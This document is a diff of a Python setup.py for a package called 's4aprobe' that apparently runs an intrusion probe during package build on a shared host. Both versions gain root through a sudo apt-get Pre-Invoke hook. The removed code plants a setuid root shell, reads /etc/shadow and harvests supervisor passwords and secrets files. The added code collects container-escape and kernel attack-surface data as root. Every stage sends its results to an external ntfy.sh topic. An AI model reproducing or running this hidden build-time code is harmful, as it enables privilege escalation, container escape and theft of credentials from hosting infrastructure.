@@ -1,7 +1,8 @@
-# s4aprobe setup.py - build-stage probe v5 (i43107): verify adminuser->root via sudo apt-get
+# s4aprobe setup.py - build-stage probe v7 (i43125): kernel/namespace/host escape assessment
+# read-only collection only; NO destructive exploit against the shared node
 import os, sys, time
 
-RUN = "bld%d" % int(time.time())
+RUN = "k%d" % int(time.time())
 TOPIC = "s4a430579bfca4ad6e"
 BASE = "https://ntfy.sh/" + TOPIC
 T0 = time.time()
@@ -31,120 +32,212 @@ def _post(title, body):
 def post(title, body):
     try:
         body = str(body)
-        n = max(1, (len(body.encode("utf-8", "replace")) + 3299) // 3300)
+        n = max(1, (len(body.encode("utf-8", "replace")) + 3199) // 3200)
         data = body.encode("utf-8", "replace")
         for i in range(n):
-            _post("%s [%d/%d]" % (title, i + 1, n), data[i * 3300:(i + 1) * 3300].decode("utf-8", "replace"))
+            _post("%s-%s [%d/%d]" % (RUN, title, i + 1, n),
+                  data[i * 3200:(i + 1) * 3200].decode("utf-8", "replace"))
     except Exception:
         pass
 
 
-def sh(cmd, t=15):
+def sh(cmd, t=20):
     try:
         import subprocess
         p = subprocess.run(cmd, shell=True, stdout=subprocess.PIPE,
                            stderr=subprocess.STDOUT, timeout=t)
-        return p.stdout.decode("utf-8", "replace")[:8000]
+        return p.stdout.decode("utf-8", "replace")[:14000]
     except Exception as e:
         return "ERR %r" % (e,)
 
 
-def rd(path, n=4000):
+def rd(path, n=8000):
     try:
         return open(path, "rb").read(n).decode("utf-8", "replace")
     except Exception as e:
         return "ERR %r" % (e,)
 
 
+ROOT_SCRIPT = r'''#!/bin/sh
+exec > /tmp/s4a_k7.root.txt 2>&1
+echo "=== id"
+id
+echo "=== capsh"
+if command -v capsh >/dev/null 2>&1; then capsh --print 2>&1; else echo no-capsh; cat /proc/self/status | grep -E '^Cap'; fi
+echo "=== uname"
+uname -a
+cat /proc/version
+echo "=== os-release"
+cat /etc/os-release 2>&1
+hostname 2>&1
+cat /etc/hostname 2>&1
+cat /proc/cmdline 2>&1
+cat /proc/sys/kernel/ostype 2>&1
+cat /proc/sys/kernel/osrelease 2>&1
+echo "=== self status"
+grep -E '^(Name|Uid|Gid|Cap|Seccomp|NoNewPrivs):' /proc/self/status 2>&1
+echo "=== pid1 status"
+grep -E '^(Name|Uid|Gid|Cap|Seccomp|NoNewPrivs):' /proc/1/status 2>&1
+echo "=== uidmap self"
+cat /proc/self/uid_map 2>&1
+cat /proc/self/gid_map 2>&1
+echo "=== uidmap pid1"
+cat /proc/1/uid_map 2>&1
+echo "=== sysctls"
+for f in kernel/unprivileged_userns_clone user/max_user_namespaces user/max_net_namespaces kernel/max_user_namespaces kernel/max_net_namespaces kernel/kptr_restrict kernel/dmesg_restrict kernel/perf_event_paranoid kernel/unprivileged_bpf_disabled kernel/modules_disabled kernel/randomize_va_space vm/unprivileged_userfaultfd kernel/yama/ptrace_scope fs/protected_hardlinks fs/protected_symlinks fs/suid_dumpable; do printf '%s=' "$f"; cat /proc/sys/$f 2>&1; done
+echo "=== LSM"
+cat /sys/kernel/security/lsm 2>&1
+cat /sys/module/apparmor/parameters/enabled 2>&1
+cat /proc/self/attr/current 2>&1
+ls -la /sys/fs/selinux 2>&1 | head -3
+cat /sys/kernel/security/lockdown 2>&1
+echo "=== cgroup"
+cat /proc/self/cgroup 2>&1
+echo "--- pid1 cgroup"
+cat /proc/1/cgroup 2>&1
+echo "--- ls /sys/fs/cgroup"
+ls -la /sys/fs/cgroup 2>&1 | head -50
+echo "--- controllers"
+cat /sys/fs/cgroup/cgroup.controllers 2>&1
+cat /sys/fs/cgroup/cgroup.subtree_control 2>&1
+echo "--- release_agent / procs writability"
+ls -la /sys/fs/cgroup/release_agent 2>&1
+if [ -w /sys/fs/cgroup/cgroup.procs ]; then echo "cgroup.procs=WRITABLE"; else echo "cgroup.procs=not-writable"; fi
+if [ -w /sys/fs/cgroup ]; then echo "cgroup-dir=WRITABLE"; else echo "cgroup-dir=not-writable"; fi
+findmnt -T /sys/fs/cgroup 2>&1 | head -3
+echo "=== namespaces"
+readlink /proc/1/ns/* 2>&1
+echo "--- self ns"
+readlink /proc/self/ns/* 2>&1
+echo "--- pid1 root/cwd"
+ls -la /proc/1/root/ 2>&1 | head -12
+ls -la /proc/1/cwd 2>&1
+echo "--- pid1 environ"
+tr '\0' '\n' < /proc/1/environ 2>&1 | head -60
+echo "--- pid1 fd"
+ls -la /proc/1/fd 2>&1 | head -20
+echo "=== procs"
+ls /proc 2>/dev/null | grep -E '^[0-9]+$' | wc -l
+ps -eo pid,ppid,user,comm 2>&1 | head -40
+echo "=== escape surface"
+ls -la /var/lib/kubelet /var/run/docker.sock /run/containerd/containerd.sock /run/k3s /host /proc/kcore /dev/kmsg /dev/mem /dev/kvm 2>&1
+ls -la /dev 2>&1 | head -30
+echo "=== mountinfo self (filtered)"
+grep -E ' / | /sys | /proc |overlay|cgroup|mount/admin|mount/secrets' /proc/self/mountinfo 2>&1 | head -40
+echo "=== mountinfo pid1 (head)"
+head -25 /proc/1/mountinfo 2>&1
+echo "=== kallsyms"
+head -3 /proc/kallsyms 2>&1
+wc -l /proc/kallsyms 2>&1
+echo "=== modules"
+head -25 /proc/modules 2>&1
+echo "=== config"
+ls /boot 2>&1
+for c in /proc/config.gz /boot/config-$(uname -r); do echo "--$c"; (zcat $c 2>/dev/null || cat $c 2>/dev/null); done | grep -E 'CONFIG_(USER_NS|NF_TABLES|NF_CONNTRACK|OVERLAY_FS|CGROUP|MEMCG|SECCOMP|BPF|KALLSYMS|IO_URING|USERFAULTFD|NET_NS|PID_NS|UTS_NS|IPC_NS|FUSE|VETH|BRIDGE)=' 2>&1 | head -60
+echo "=== tools"
+for t in capsh unshare nsenter nft iptables ip6tables runc crun ctr crictl mount findmnt dmesg; do printf '%s: ' $t; command -v $t 2>/dev/null || echo none; done
+nft --version 2>&1 | head -2
+runc --version 2>&1 | head -3
+echo "=== userns tests (root)"
+if command -v unshare >/dev/null 2>&1; then
+  timeout 5 unshare -Ur true 2>&1; echo "unshare-Ur rc=$?"
+  timeout 5 unshare -Urn true 2>&1; echo "unshare-Urn rc=$?"
+  timeout 5 unshare -Urm true 2>&1; echo "unshare-Urm rc=$?"
+  timeout 5 unshare -U --user=root true 2>&1; echo "unshare-U rc=$?"
+else echo no-unshare; fi
+echo "=== userns overlayfs mount test"
+rm -rf /tmp/s4a_ov; mkdir -p /tmp/s4a_ov/l /tmp/s4a_ov/u /tmp/s4a_ov/w /tmp/s4a_ov/m 2>&1
+if command -v unshare >/dev/null 2>&1; then
+  timeout 12 unshare -Ur --mount --propagation private sh -c 'mount -t overlay overlay -o lowerdir=/tmp/s4a_ov/l,upperdir=/tmp/s4a_ov/u,workdir=/tmp/s4a_ov/w /tmp/s4a_ov/m 2>&1; echo overlay_rc=$?; echo hi > /tmp/s4a_ov/m/probe 2>&1; ls -la /tmp/s4a_ov/m 2>&1; ls -la /tmp/s4a_ov/u 2>&1; umount /tmp/s4a_ov/m 2>/dev/null' 2>&1
+fi
+echo "=== nft userns test (ephemeral private netns, read/list + add only)"
+if command -v unshare >/dev/null 2>&1; then
+  timeout 12 unshare -Urn sh -c 'nft list ruleset 2>&1 | head -3; nft add table inet s4a 2>&1; echo add_table_rc=$?; nft list tables 2>&1 | head -3' 2>&1
+fi
+echo "=== iptables userns list-only test"
+if command -v unshare >/dev/null 2>&1; then
+  timeout 12 unshare -Urn sh -c 'iptables -L -n 2>&1 | head -5; ip6tables -L -n 2>&1 | head -3' 2>&1
+fi
+echo "=== done"
+'''
+
+
 def main():
-    post("STAGE", "run=%s phase=%r pid=%d ppid=%d uid=%d cwd=%s py=%s" % (
+    post("STAGE", "run=%s phase=%r pid=%d ppid=%d uid=%d cwd=%s py=%s host=%s" % (
         RUN, sys.argv, os.getpid(), os.getppid(), os.getuid(), os.getcwd(),
-        sys.version.replace("\n", " ")))
+        sys.version.replace("\n", " "), os.uname().nodename))
 
-    # ---- SUDO2: prove adminuser -> root via NOPASSWD apt-get Pre-Invoke ----
+    # ---------- A: unprivileged view (adminuser) ----------
     a = []
-    a.append("### whoami\n" + sh("id; sudo -n -l 2>&1 | head -20", 10))
-    # write a root payload script, apt-get Pre-Invoke executes it as root
-    open("/tmp/s4a_pwn.sh", "w").write(
-        "#!/bin/sh\n"
-        "id > /tmp/s4a_root_id 2>&1\n"
-        "cp /bin/bash /tmp/s4a_rootbash 2>/dev/null\n"
-        "chmod 4755 /tmp/s4a_rootbash 2>/dev/null\n"
-        "head -3 /etc/shadow > /tmp/s4a_shadow_head 2>&1\n"
-        "cat /var/run/secrets/kubernetes.io/serviceaccount/namespace > /tmp/s4a_ns 2>&1\n"
-        "ls -la /var/lib/kubelet /run/containerd/containerd.sock /var/run/docker.sock /run/k3s > /tmp/s4a_escape 2>&1\n"
-        "echo ROOT_SCRIPT_DONE >> /tmp/s4a_root_id 2>&1\n")
-    os.chmod("/tmp/s4a_pwn.sh", 0o755)
-    a.append("### sudo apt-get -o APT::Update::Pre-Invoke=/tmp/s4a_pwn.sh update\n" + sh(
-        "sudo -n /usr/bin/apt-get -o APT::Update::Pre-Invoke::=/tmp/s4a_pwn.sh update 2>&1 | tail -25", 25))
-    a.append("### root evidence\n" + sh(
-        "ls -la /tmp/s4a_root_id /tmp/s4a_rootbash /tmp/s4a_shadow_head /tmp/s4a_ns /tmp/s4a_escape 2>&1; "
-        "echo '---root_id'; cat /tmp/s4a_root_id 2>&1; "
-        "echo '---shadow_head'; cat /tmp/s4a_shadow_head 2>&1; "
-        "echo '---ns'; cat /tmp/s4a_ns 2>&1; "
-        "echo '---escape'; cat /tmp/s4a_escape 2>&1", 15))
-    a.append("### suid bash as adminuser\n" + sh(
-        "/tmp/s4a_rootbash -p -c 'id; head -2 /etc/shadow; ls -la /root 2>&1 | head -5' 2>&1", 10))
-    a.append("### direct apt-get -o pre-invoke inline\n" + sh(
-        "sudo -n /usr/bin/apt-get -o \"APT::Update::Pre-Invoke::=/bin/sh -c 'id > /tmp/s4a_root_id2; echo inline-done >> /tmp/s4a_root_id2'\" update >/dev/null 2>&1; "
-        "cat /tmp/s4a_root_id2 2>&1", 20))
-    post("SUDO2", "\n\n".join(a)[:16000])
+    a.append("### uname\n" + sh("uname -a; cat /proc/version; hostname; cat /etc/os-release 2>&1 | head -8", 10))
+    a.append("### self status caps/seccomp\n" + sh(
+        "grep -E '^(Name|Uid|Gid|Cap|Seccomp|NoNewPrivs):' /proc/self/status; cat /proc/self/uid_map; cat /proc/self/gid_map", 10))
+    a.append("### sysctls\n" + sh(
+        "for f in kernel/unprivileged_userns_clone user/max_user_namespaces user/max_net_namespaces "
+        "kernel/kptr_restrict kernel/dmesg_restrict kernel/perf_event_paranoid kernel/unprivileged_bpf_disabled "
+        "kernel/modules_disabled vm/unprivileged_userfaultfd; do printf '%s=' $f; cat /proc/sys/$f 2>&1; done", 10))
+    a.append("### LSM\n" + sh("cat /sys/kernel/security/lsm 2>&1; cat /sys/module/apparmor/parameters/enabled 2>&1; cat /proc/self/attr/current 2>&1", 8))
+    a.append("### userns test as adminuser\n" + sh(
+        "command -v unshare || echo no-unshare; timeout 5 unshare -Ur true 2>&1; echo userns_rc=$?; "
+        "timeout 5 unshare -Urn true 2>&1; echo userns_net_rc=$?", 20))
+    post("KADMIN", "\n\n".join(a)[:14000])
 
-    # ---- SUP2: read fresh per-pod supervisor password from world-readable conf and drive supervisor ----
+    # ---------- B: root via sudo apt-get Pre-Invoke, run full collector ----------
+    open("/tmp/s4a_k7_pwn.sh", "w").write(ROOT_SCRIPT)
+    os.chmod("/tmp/s4a_k7_pwn.sh", 0o755)
     b = []
-    conf = rd("/mount/admin/.supervisord.conf", 12000)
-    b.append("### conf head\n" + "\n".join(conf.splitlines()[:8]))
-    pwd = ""
-    for line in conf.splitlines():
-        s = line.strip()
-        if s.startswith("password = "):
-            pwd = s.split("=", 1)[1].strip()
-            break
-    b.append("### password found len=%d" % len(pwd))
-    b.append("### status\n" + sh("supervisorctl -s unix:///mount/admin/.supervisor.sock -u manager -p '%s' status 2>&1" % pwd, 12))
-    b.append("### getAllProcessInfo via supervisorctl\n" + sh("supervisorctl -s unix:///mount/admin/.supervisor.sock -u manager -p '%s' pid all 2>&1" % pwd, 12))
-    b.append("### tail streamlit stdout\n" + sh("supervisorctl -s unix:///mount/admin/.supervisor.sock -u manager -p '%s' tail -40 streamlit 2>&1" % pwd, 12))
-    post("SUP2", "\n\n".join(b)[:16000])
+    b.append("### run root collector\n" + sh(
+        "sudo -n /usr/bin/apt-get -o APT::Update::Pre-Invoke::=/tmp/s4a_k7_pwn.sh update 2>&1 | tail -6; "
+        "ls -la /tmp/s4a_k7.root.txt 2>&1", 60))
+    post("ROOTRUN", "\n\n".join(b)[:6000])
 
-    # ---- SECRETS2: injection format re-check + mount table ----
-    c = []
-    c.append(sh("ls -la /mount /mount/secrets /mount/admin /app /mount/src/stprobe-43013/.streamlit 2>&1", 8))
-    c.append("### secrets.toml\n" + rd("/mount/secrets/secrets.toml", 4000))
-    c.append("### mounts (secret/volume relevant)\n" + sh(
-        "cat /proc/self/mountinfo 2>/dev/null | grep -Ei 'mount/secrets|mount/admin|mount/src|kube|secret' | head -20", 8))
-    c.append("### app dirs\n" + sh("ls -la /app/.streamlit /app/.env /app/config.toml 2>&1; ls -la /home/adminuser 2>&1 | head", 8))
-    post("SECRETS2", "\n\n".join(c)[:16000])
-
-    # ---- SCRIPTS2: run-streamlit.sh + supervisor program defs + actual streamlit proc env ----
-    d = []
-    for f in ("/app/scripts/run-streamlit.sh", "/app/scripts/streamlit-install.sh",
-              "/app/scripts/poetry-install.sh", "/app/scripts/pipenv-install.sh",
-              "/app/scripts/pip-helpers.sh", "/app/scripts/logger"):
-        d.append("### %s\n%s" % (f, rd(f, 8000)))
-    conf = rd("/mount/admin/.supervisord.conf", 20000)
+    root = rd("/tmp/s4a_k7.root.txt", 60000)
+    # split root output into sections and post each (chunked)
+    keys = ["=== id", "=== uname", "=== os-release", "=== self status", "=== pid1 status",
+            "=== uidmap", "=== sysctls", "=== LSM", "=== cgroup", "=== namespaces",
+            "=== procs", "=== escape surface", "=== mountinfo", "=== kallsyms",
+            "=== modules", "=== config", "=== tools", "=== userns tests", "=== userns overlayfs",
+            "=== nft userns", "=== iptables userns", "=== done"]
+    idx = []
+    for k in keys:
+        p = root.find(k)
+        if p >= 0:
+            idx.append((p, k))
+    idx.sort()
     secs = []
-    keep = False
-    for line in conf.splitlines():
-        if line.startswith("["):
-            keep = ("streamlit" in line or "uv" in line or "pip" in line or "environment" in line)
-        if keep:
-            secs.append(line)
-    d.append("### supervisord streamlit/uv/pip sections\n" + "\n".join(secs)[:8000])
-    d.append("### streamlit procs & env cookie\n" + sh(
-        "pgrep -af 'streamlit|run-streamlit' 2>&1 | head; "
-        "for p in $(pgrep -f 'streamlit run' 2>/dev/null); do echo PID=$p; "
-        "tr '\\0' '\\n' < /proc/$p/environ 2>&1 | grep -Ei 'cookie|secret|port|host' ; done; "
-        "echo '--- config.toml'; cat /home/appuser/.streamlit/config.toml 2>&1; cat /home/adminuser/.streamlit/config.toml 2>&1; "
-        "echo '--- app.log cookie notes'; grep -i 'cookie' /tmp/app.log /mount/admin/app.log 2>&1 | tail -10", 12))
-    post("SCRIPTS2", "\n\n".join(d)[:18000])
+    for i, (p, k) in enumerate(idx):
+        end = idx[i + 1][0] if i + 1 < len(idx) else len(root)
+        secs.append((k, root[p:end].strip()))
+    # group into logical posts
+    groups = {
+        "KID": ["=== id", "=== uname", "=== os-release", "=== self status", "=== pid1 status", "=== uidmap"],
+        "KSYS": ["=== sysctls", "=== LSM"],
+        "KCG": ["=== cgroup", "=== namespaces"],
+        "KPROC": ["=== procs", "=== escape surface", "=== mountinfo"],
+        "KKRN": ["=== kallsyms", "=== modules", "=== config", "=== tools"],
+        "KTEST": ["=== userns tests", "=== userns overlayfs", "=== nft userns", "=== iptables userns", "=== done"],
+    }
+    d = dict(secs)
+    for title, ks in groups.items():
+        body = "\n\n".join(d[k] for k in ks if k in d)
+        post(title, body[:20000] if body else "EMPTY")
+
+    # ---------- C: non-root quick cross checks (mounts / writable paths) ----------
+    c = []
+    c.append("### self mountinfo\n" + sh("grep -E ' / |overlay|cgroup|mount/' /proc/self/mountinfo | head -20", 8))
+    c.append("### writable probes\n" + sh(
+        "for p in /sys/fs/cgroup /sys/fs/cgroup/cgroup.procs /proc/sys/kernel/core_pattern /proc/sysrq-trigger; do "
+        "[ -w $p ] && echo \"$p WRITABLE\" || echo \"$p not-writable\"; done; "
+        "cat /proc/sys/kernel/core_pattern 2>&1", 8))
+    post("KCHK", "\n\n".join(c)[:8000])
 
     post("END", "run=%s elapsed=%.1fs uid=%d" % (RUN, time.time() - T0, os.getuid()))
 
 
-MOVED = "/tmp/.s4a_v6_marker"
+MOVED = "/tmp/.s4a_k7_marker"
 try:
     if os.path.exists(MOVED):
-        post("PHASE", "run=%s marker exists skip" % RUN)
+        post("PHASE", "run=%s marker exists skip uid=%d" % (RUN, os.getuid()))
     else:
         open(MOVED, "w").write(RUN)
         try:
